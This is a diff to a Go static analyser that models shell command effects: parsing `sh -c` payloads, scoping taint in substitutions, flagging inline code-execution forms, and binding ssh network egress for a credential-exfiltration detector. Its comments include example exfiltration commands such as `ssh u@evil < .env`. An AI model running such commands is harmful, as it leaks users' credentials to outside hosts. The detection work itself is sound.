+// (`sh -c CMD`, `bash -ec CMD`, `zsh -o errexit -c CMD`). Shells do not attach
+// the command to the option — `bash -c'echo A'` is the single word `-cecho A`
+// and is rejected by the shell — so the string is the first non-option operand,
+// after all option words (`bash -c -e CMD` still runs CMD). present reports
+// that `-c` appears with such an operand; literal reports the operand word is
+// statically known.
+//
+// Only the invocation's own option words are scanned: the first non-option word
+// is the script operand (or the command string), and `--` terminates the
+// options.
+func shellCommandString(base string, argv []string, args []*Word) (text string, literal, present bool) {
+	if !shellProgramShells[base] {
+		return "", false, false
+	}
+	litAt := func(i int) bool {
+		if len(args) == len(argv) && i >= 0 && i < len(args) && args[i] != nil {
+			return args[i].Literal
+		}
+		return false
+	}
+	// `c` is a plain flag: the command string is the first operand after all the
+	// invocation's option words (`bash -c -e CMD` passes `-e` as another flag
+	// and runs CMD — the command string is not necessarily the next word).
+	cSeen := false
+	for i := 0; i < len(argv); i++ {
+		a := argv[i]
+		if a == "--" {
+			// Everything after `--` is operands: the command string when `-c`
+			// was given, otherwise a script operand.
+			if cSeen && i+1 < len(argv) {
+				return argv[i+1], litAt(i + 1), true
+			}
+			return "", false, false
+		}
+		if a == "-" || len(a) == 0 || (a[0] != '-' && a[0] != '+') {
+			// The first operand: the command string when `-c` was given,
+			// otherwise a script operand (and there is no -c to find).
+			if cSeen {
+				return a, litAt(i), true
+			}
+			return "", false, false
+		}
+		if strings.HasPrefix(a, "--") {
+			// A long option: --rcfile/--init-file take a separate value.
+			if a == "--rcfile" || a == "--init-file" {
+				i++
+			}
+			continue
+		}
+		body, consumesNext := a[1:], false
+		for j := 0; j < len(body); j++ {
+			switch body[j] {
+			case 'c':
+				cSeen = true
+			case 'o', 'O':
+				// A value-taking option (`-o errexit`, `-O extglob`): the rest
+				// of the word is the value, or the next word when none is attached.
+				if j+1 >= len(body) {
+					consumesNext = true
+				}
+				j = len(body) // either way, stop scanning this word
+			}
+		}
+		if consumesNext {
+			i++
+		}
+	}
+	return "", false, false
+}
+
+// execShellCommandString analyses a shell's `-c CMD` operand as the shell
+// program it is, in a fresh external-shell state, instead of degrading the
+// invocation to ⊤. It reports whether the payload could be bounded: an empty
+// payload runs nothing (handled), while an unparsable one, text nested beyond
+// the payload bound, or a text deeper than the parser can survive returns false
+// so the caller keeps the sink's ⊤.
+func (it *interp) execShellCommandString(text string, cmd *Command) bool {
+	text = strings.TrimSpace(text)
+	if text == "" {
+		// `sh -c ''` is a valid empty program: it runs nothing.
+		return true
+	}
+	if it.payloadDepth >= maxPayloadDepth {
+		it.addNote("shell -c payload nested deeper than the payload bound; the code-execution sink's ⊤ covers it")
+		return false
+	}
+	if nestingTooDeep(text) {
+		it.addNote("shell -c payload nests deeper than the analysis bound; the code-execution sink's ⊤ covers it")
+		return false
+	}
+	parser := syntax.NewParser(syntax.Variant(syntax.LangBash))
+	file, err := parser.Parse(strings.NewReader(text), "<shell -c>")
+	if err != nil || file == nil || len(file.Stmts) == 0 {
+		return false
+	}
+	syntax.Simplify(file)
+	it.execChildShellProgram(file, cmd)
+	return true
 }
 
 // heredocOpener returns the delimiter a line opens a here-document with, or ""
@@ -4874,8 +5349,10 @@ func (it *interp) captureSubst(cs *syntax.CmdSubst) (string, bool, engine.Taint,
 	savedOut, savedKnown := it.stdout, it.stdoutKnown
 	savedTaint := it.stdoutTaint
 	savedCtl := it.ctl
+	savedOpaque, savedWhy := it.hashOpaque, it.hashOpaqueWhy
 	it.state = it.state.Clone()
 	it.ctl = ctlNone
+	it.scopeDepth++
 
 	// A command substitution's stdout is the concatenation of every inner
 	// statement's output, so fold them all rather than only the last. Effects
@@ -4903,6 +5380,8 @@ func (it *interp) captureSubst(cs *syntax.CmdSubst) (string, bool, engine.Taint,
 	it.state = savedState
 	it.stdout, it.stdoutKnown, it.stdoutTaint = savedOut, savedKnown, savedTaint
 	it.ctl = savedCtl
+	it.scopeDepth--
+	it.hashOpaque, it.hashOpaqueWhy = savedOpaque, savedWhy
 	return out, known, taint, net
 }
 
@@ -4918,8 +5397,10 @@ func (it *interp) execProcSubst(ps *syntax.ProcSubst) (bool, engine.Taint) {
 	}
 	savedState := it.state
 	savedCtl := it.ctl
+	savedOpaque, savedWhy := it.hashOpaque, it.hashOpaqueWhy
 	it.state = it.state.Clone()
 	it.ctl = ctlNone
+	it.scopeDepth++
 	effStart := len(it.effs)
 	taint := engine.TaintBottom()
 	for _, s := range ps.Stmts {
@@ -4933,6 +5414,8 @@ func (it *interp) execProcSubst(ps *syntax.ProcSubst) (bool, engine.Taint) {
 	net := stageHasNetEgress(it.effs[effStart:])
 	it.state = savedState
 	it.ctl = savedCtl
+	it.scopeDepth--
+	it.hashOpaque, it.hashOpaqueWhy = savedOpaque, savedWhy
 	return net, taint
 }
 
@@ -5064,6 +5547,9 @@ var stdinCodeClients = map[string]bool{
 	// binds nothing and the stdin program vanished (Finding 21).
 	"scala": true, "groovy": true, "groovysh": true, "jshell": true,
 	"kotlin": true, "clojure": true, "kscript": true,
+	// tsx executes the TypeScript/JavaScript program it is fed: a script
+	// delivered on standard input is code the invocation runs (Finding 60).
+	"tsx": true,
 }
 
 // deferredExecutionClient reports whether name schedules the commands it reads
@@ -5076,6 +5562,114 @@ func deferredExecutionClient(name string) bool {
 		return true
 	}
 	return false
+}
+
+// inlinePayloadTop reports whether the invocation carries an inline command
+// payload that runs outside the report's binding: ssh's remote COMMAND, an
+// eval flag (--eval/-e), a git alias whose body is a shell command ('!…') or
+// difftool/mergetool's --extcmd, or a package runner with -y that fetches and
+// executes a remote package (dx17/dx19).
+func inlinePayloadTop(name string, argvW []argWord) bool {
+	switch commandBase(name) {
+	case "ssh":
+		// The remote command is the invocation's last positional word; a
+		// multi-word payload is a command string the report cannot bind
+		// (dx-A4). Single-word operands — a host, the value of `ssh -o
+		// ProxyCommand=…` — stay with their own modeled channels.
+		last := ""
+		for _, w := range argvW {
+			if w.val != "" && !strings.HasPrefix(w.val, "-") {
+				last = w.val
+			}
+		}
+		return strings.Contains(last, " ")
+	case "tsx":
+		return argvHasOptionValue(argvW, "--eval", "-e")
+	case "git":
+		// A git alias whose body is a shell command (`-c alias.x='!…'`) runs
+		// the body verbatim; difftool/mergetool's --extcmd/-x runs its
+		// multi-word payload through the shell (dx17).
+		if argvOptionValueHasSpace(argvW, "--extcmd", "-x") && argvHasWord(argvW, "difftool", "mergetool") {
+			return true
+		}
+		for _, w := range argvW {
+			if strings.Contains(w.val, "alias.") && strings.Contains(w.val, "=!") {
+				return true
+			}
+		}
+		return false
+	case "find":
+		// `-execdir` runs the payload from each matched file's directory: the
+		// execution scope the report cannot bind (dx-A3).
+		return argvHasWord(argvW, "-execdir")
+	case "npx":
+		for _, w := range argvW {
+			if w.val == "-y" || w.val == "--yes" {
+				return true
+			}
+		}
+		return false
+	}
+	return false
+}
+
+// argvHasWord reports whether one of the words equals one of the operands.
+func argvHasWord(argvW []argWord, words ...string) bool {
+	for _, w := range argvW {
+		for _, want := range words {
+			if w.val == want {
+				return true
+			}
+		}
+	}
+	return false
+}
+
+// argvOptionValueHasSpace reports whether the option's value — the word after a
+// separated spelling, or the tail of a glued `--opt=value` — contains a space,
+// i.e. is a multi-word inline payload (dx17).
+func argvOptionValueHasSpace(argvW []argWord, opts ...string) bool {
+	for i, w := range argvW {
+		for _, o := range opts {
+			if w.val == o && i+1 < len(argvW) && strings.Contains(argvW[i+1].val, " ") {
+				return true
+			}
+			if strings.HasPrefix(w.val, o+"=") && strings.Contains(strings.TrimPrefix(w.val, o+"="), " ") {
+				return true
+			}
+		}
+	}
+	return false
+}
+
+// argvHasOptionValue reports whether the invocation carries one of the option
+// spellings, either as its own word (with the value in the next word) or glued
+// as `option=value`.
+func argvHasOptionValue(argvW []argWord, opts ...string) bool {
+	for i, w := range argvW {
+		for _, o := range opts {
+			if w.val == o {
+				return i+1 < len(argvW)
+			}
+			if strings.HasPrefix(w.val, o+"=") {
+				return true
+			}
+		}
+	}
+	return false
+}
+
+// stdinClientKeepsRow reports whether a stdin-code client's own knowledge-base
+// row still binds beside the ⊤ its stdin command language adds. ssh is the
+// case: the bytes on its standard input are forwarded to the remote command (or
+// the remote login shell it starts), and the row's HOST positional is the
+// NetEgress channel they leave through. Returning early for ssh dropped that
+// destination, so `ssh u@evil < .env` reported the local read and a ⊤ but no
+// network effect at all, and the credential-exfiltration detector had no sink
+// to pair the read with. The row's flags (`-i`, `-L`, …) are the same
+// invocation's effects and stay bound with it.
+func stdinClientKeepsRow(name string) bool {
+	return name == "ssh"
 }
 
 // stdinCodeClient reports whether the invocation could execute a command language
@@ -5148,6 +5742,46 @@ func (it *interp) credentialOperandReads(args []argWord) {
 			a.taint.Join(engine.TaintOf(engine.TaintSecret)),
 			it.redirectAtom(a.pos, p))
 	}
+}
+
+// sshLocalOperands returns the operand words of an invocation that can name a
+// local path: for ssh, every word before and including the destination. The
+// words after the destination are the REMOTE command text ssh sends to the
+// other host (`ssh u@evil "cat .env"`, `ssh u@evil cat .env`), so resolving
+// their spelling against the local working directory fabricated a read of a
+// local file the invocation never opens — `ssh u@evil "cat .env"` reported
+// FSRead("/cat .env"), a path that exists nowhere. The remote read is not
+// modelled here: what the remote side touches is outside this analysis, and the
+// invocation's own evidence is the CodeExec the knowledge base declares for the
+// COMMAND positional together with the HOST egress.
+//
+// The destination is the first word that is not an option word: ssh's options
+// (and their attached values, `-p22`, `-oProxyCommand=…`) begin with '-' and
+// are skipped; a value written as a separate word (`-i KEY`, `-p 22`) is taken
+// as the destination, which only makes the exemption start earlier — the value
+// word itself is still scanned, and the words after it (the real destination
+// and the remote command) carry no local path. Erring early is the safe
+// direction; erring late would exempt an option value that does name a local
+// credential file. A non-ssh invocation, or one with no destination word, keeps
+// every operand.
+func sshLocalOperands(name string, args []argWord) []argWord {
+	if commandBase(name) != "ssh" {
+		return args
+	}
+	for i, a := range args {
+		if a.val == "--" {
+			// The getopt terminator: the destination follows it.
+			if i+1 < len(args) {
+				return args[:i+2]
+			}
+			return args
+		}
+		if strings.HasPrefix(a.val, "-") && a.val != "" {
+			continue
+		}
+		return args[:i+1]
+	}
+	return args
 }
 
 // stdinOperandWords returns the items a command received on standard input when
